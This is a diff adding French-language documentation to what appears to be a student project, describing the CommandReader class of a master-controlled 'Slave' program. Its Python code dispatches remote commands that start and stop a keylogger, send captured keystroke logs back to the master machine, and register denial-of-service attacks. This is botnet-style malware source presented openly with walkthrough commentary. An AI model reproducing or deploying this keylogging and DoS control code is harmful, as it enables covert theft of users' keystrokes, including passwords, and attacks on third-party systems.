@@ -143,3 +143,92 @@ def is_dos_input(msg):
 ```
 
 </details>
+
+***
+
+### Classe CommandReader
+
+Cette classe sert d’interpréteur de commandes **pour les Slaves**. Etant donné qu'un certain nombres de choses étaient nécessaire à la lecture de ces commandes (comme le socket utilisé dans la connexion), j'ai trouvé plus simple de créer un objet où je pouvais enregistrer ces "choses" dans ses champs
+
+### Champs
+
+* socket, le socket de la connexion Slave-Master
+* key_logger, le key_logger du Slave
+* hostname, le nom d'hôte du Slave
+* ip, l'adresse ip du Slave
+* com_manager, le gestionnaire de communication Slave-Master du Slave
+
+### Initialisation
+
+L'initialisation ne fait rien de plus que de définir les champs
+
+```python
+    def __init__(self, server_socket, key_logger, com_manager):
+        self.socket = server_socket
+        self.key_logger = key_logger
+        self.hostname, self.ip = LogManager.get_data()
+        self.com_manager = com_manager
+```
+
+### Méthodes
+
+* ### client_read_command(self, msg)
+
+Cette méthode lit et exécute les commandes que la machine esclave reçoit. Le fonctionnement de cette méthode est très similaire à celui de la fonction server_read_command
+
+On peut voir dans cette méthode le résultat de la simplification de pas mal de code via l'utilisation des objets créés:
+
+```python
+self.com_manager.send_message("Starting log")
+```
+
+Pour prévenir la machine maitre du démarrage du key_logger (pas besoin d'encoder le message, com_manager le fait pour moi)
+
+```python
+self.key_logger.start()
+```
+
+démarre le key logger. Beaucoup plus facile à lire/comprendre que de passer par les champs de key_logger
+
+```python
+LogManager.send_key_log(self.com_manager)
+```
+
+permet l'envoie des données du key_logger. Le CommunicationManager est évidemment nécessaire pour communiquer avec la machine maitre
+
+```python
+DOSManager.register_dos(msg[4:])
+```
+
+Cette ligne permet de programmer/enregistrer un nouveau DOS. le [4:] permet d'omettre le 'dos ' du message, qui n'est alors plus nécessaire pour le reste de l'exécution de la commande
+
+<details>
+
+<summary>client_read_command</summary>
+
+```python
+    def client_read_command(self, msg):
+        if msg == 'start log':
+            self.com_manager.send_message("Starting log")
+            self.key_logger.start()
+            LogManager.save_host_log(self.socket)
+
+        elif msg == 'stop log':
+            self.com_manager.send_message("Stopping log")
+            self.key_logger.stop()
+
+        elif msg.startswith('send log'):
+            if len(msg.split()) > 2:
+                if Common.is_int(msg.split()[2]):
+                    self.com_manager.send_message("Sending logs...")
+                    LogManager.send_key_log(self.com_manager, int(msg.split()[2]))
+
+            else:
+                self.com_manager.send_message("Sending logs...")
+                LogManager.send_key_log(self.com_manager)
+
+        elif msg.startswith('dos') and len(msg) > 3:
+            DOSManager.register_dos(msg[4:])
+```
+
+</details>
